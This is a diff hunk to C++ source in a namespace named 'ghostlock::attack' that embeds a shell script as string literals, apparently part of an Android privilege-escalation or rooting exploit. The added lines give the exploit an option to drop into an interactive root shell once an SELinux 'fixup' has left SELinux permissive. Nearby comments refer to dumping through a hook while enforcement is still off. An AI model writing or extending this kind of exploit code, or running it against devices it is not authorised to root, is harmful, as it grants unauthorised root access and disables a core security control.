@@ -749,6 +749,17 @@ namespace ghostlock::attack {
             "  unload_switch_module\n"
             "}\n"
             "if [ \"$FIXUP_RC\" -eq 0 ]; then\n"
+            /* Root-shell debug arm (execute.sh --shell): the worker's stdio is
+             * a pty slave, so after the SELinux repair drop to an interactive
+             * root shell instead of loading a manager. SELinux stays
+             * permissive until reboot; `exit` ends the session. */
+            "  if [ \"${GHOSTLOCK_ROOT_SHELL:-0}\" = \"1\" ]; then\n"
+            "    echo \"[+] SELinux fixup rc=0\"\n"
+            "    echo \"[+] root shell: no handoff; SELinux stays permissive until reboot\"\n"
+            "    echo \"[+] root shell: type exit to end the session\"\n"
+            "    echo \"[*] root shell (no handoff)\" >>\"$LOG\"\n"
+            "    exec /system/bin/sh -i\n"
+            "  fi\n"
             /* The core dumps through the hook while still permissive, before
              * any manager's init can re-enforce and close the dump path. */
             "  handoff_run\n"
